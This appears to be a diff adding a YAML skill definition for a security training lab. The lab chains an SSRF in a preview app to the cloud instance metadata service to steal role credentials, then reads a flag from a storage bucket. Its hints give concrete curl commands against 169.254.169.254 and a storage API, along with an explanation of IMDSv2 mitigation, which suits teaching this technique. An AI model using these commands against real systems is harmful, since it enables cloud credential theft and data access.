@@ -1,0 +1,21 @@
+skill: b5-cloud-privesc
+title: "Cloud privilege escalation: SSRF to instance credentials"
+minutes: 20
+explain_prompt: >
+  Walk through the SSRF-to-IMDS-to-storage chain step by step as if briefing a teammate,
+  then explain why IMDSv2 breaks it and how the instance role's permissions decide the blast
+  radius. Name the configuration changes you would make.
+lab:
+  id: b5-cloud-privesc-lab
+  title: "Lab: chain an SSRF into cloud credential theft"
+  objective: >
+    Chain the preview app's SSRF to the instance metadata service, steal the role's token,
+    and read the flag from the prod-secrets bucket on the storage API.
+  compose: lab/docker-compose.yml
+  shell:
+    service: attacker
+    user: hacker
+  hints:
+    - "From the attacker box the preview app is at http://web:8000. Read http://web:8000/ for how it works, then make it fetch a URL of your choosing. The app, not you, does the fetching: that is the point."
+    - "Point the SSRF at the metadata service. Try: curl -s 'http://web:8000/preview?url=http://169.254.169.254/latest/meta-data/iam/security-credentials/'. That gives the role name; fetch that path next to get the credentials JSON, including the Token."
+    - "Take the Token from the credentials and use it against storage:9000 directly from the attacker box: curl -s -H 'X-Amz-Security-Token: <token>' http://storage:9000/ to list buckets, then .../prod-secrets/flag.txt. You pass the token; you do not need the SSRF for this last step."
